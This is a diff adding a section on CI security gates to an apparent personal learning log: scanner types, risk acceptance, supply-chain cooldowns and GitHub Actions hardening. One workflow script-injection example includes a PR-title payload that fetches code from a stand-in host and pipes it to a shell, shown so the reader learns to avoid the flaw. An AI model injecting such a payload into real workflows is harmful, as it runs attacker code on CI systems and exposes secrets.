@@ -314,6 +314,30 @@ Sessions so far: 2026-11-28 → 29 (Lessons 1, 1b–1e, the checkpoint and its r
 - **Someone else's order is a 404, even for an admin:** the query is `WHERE id = … AND user_sub = …`. Changing an ID in a URL to read other people's data is called **BOLA/IDOR** (#1 in the OWASP API Security Top 10). 404, not 403, so the answer doesn't confirm the order exists. The `admin` group only allows adding products.
 - **409 vs 422:** the same Idempotency-Key with a different body → **409 Conflict** (clashes with what's already stored). An unknown product → **422** (the request itself is invalid).
 
+
+## 26. CI security gates (Phase 2, 2026-12-01)
+- **Four kinds of scanning, by what they look at:**
+  - **SAST** (semgrep, CodeQL): *our own code*, without running it. "This SQL is built with an f-string", "this URL comes from input".
+  - **SCA** (trivy fs, Dependabot): *other people's code we depend on*. Lockfiles are compared with databases of known CVEs.
+  - **IaC / config** (checkov, trivy misconfig, hadolint): *how things are set up*. Dockerfiles, Terraform, Kubernetes, the API contract.
+  - **DAST** (ZAP, Phase 7): the *running* app, attacked from outside like a stranger would. The only one that needs a deployed app.
+  - Plus **secrets** (gitleaks: the whole git history) and **image** scanning (trivy image: everything inside the built image, base OS included).
+- **SARIF** = one JSON format for "findings" that every scanner can write. GitHub reads it into the Security tab and PR annotations, so 6 different tools show up in one place.
+- **Why the gate is "fixable High/Critical":** a gate that fails on things nobody can fix (Debian's libssl CVE with no fix yet) gets switched off within a week. `--ignore-unfixed` fails only when an upgrade exists; the unfixable ones are still *reported*.
+- **Accepting a risk = narrow + reason + expiry:** `.trivyignore.yaml` names the CVE, the library and the file, says why, and expires (2027-01-31). After that the finding comes back and the PR fails again, so nobody forgets it. Tested: with a past date the gate fails.
+- **Triage, three answers:** *fix it* (the unbounded product list, SQL built with f-strings), *accept it in the code with the reason* (`# nosemgrep: <rule>`, `# checkov:skip=<id>:<reason>`, never a global skip), or *it's a false positive, say why* (the healthcheck URL is fixed). The scanners found 2 real improvements in code that already passed 300+ tests.
+- **Secure by default:** the API contract used to say "public unless a route says otherwise". Flipped: a new route that forgets its security is protected, not public. Defaults matter because people forget.
+- **Supply-chain cooldown:** npm `min-release-age=7`, uv `exclude-newer = "7 days"`, Dependabot `cooldown: 7`. Malicious releases (npm worms, hijacked packages) are usually found and pulled within days; waiting a week avoids most of them. It made us step uvicorn back from a 3-day-old release.
+- **Workflow security (what zizmor checks):**
+  - `permissions: {}` at the top, then the minimum per job: a compromised step can't push code or edit releases.
+  - Actions pinned by **commit SHA**; tags can be moved (tj-actions 2025). Tool images pinned by **digest**.
+  - `persist-credentials: false`: don't leave the token in `.git/config` for later steps to read.
+  - `pull_request`, never `pull_request_target`: a stranger's PR (from a fork) gets a read-only token and no secrets.
+  - **Script injection:** `run: echo "${{ github.event.pull_request.title }}"` pastes the title INTO the script; a title like `"; curl evil.sh | sh; echo "` runs. Pass it through `env:` and use `"$TITLE"` instead.
+  - `--redact` on gitleaks: CI logs of a public repo are public; never print a found secret there.
+- **Defense in layers, seen in the demo PR:** the laptop hook blocked the fake key; `--no-verify` skipped it; CI caught it anyway. GitHub's push protection didn't block it (it only knows real provider patterns), which is why gitleaks exists.
+- **A green check proves only what it ran.** After each CI run we read the logs: test counts (164 / 148 / 57, 0 skipped), "sha256 verified" for every downloaded tool, and the 5 "open alerts" that turned out to be accepted findings GitHub still displayed.
+
 ---
 
 ## Misconceptions corrected (keep an eye on these)
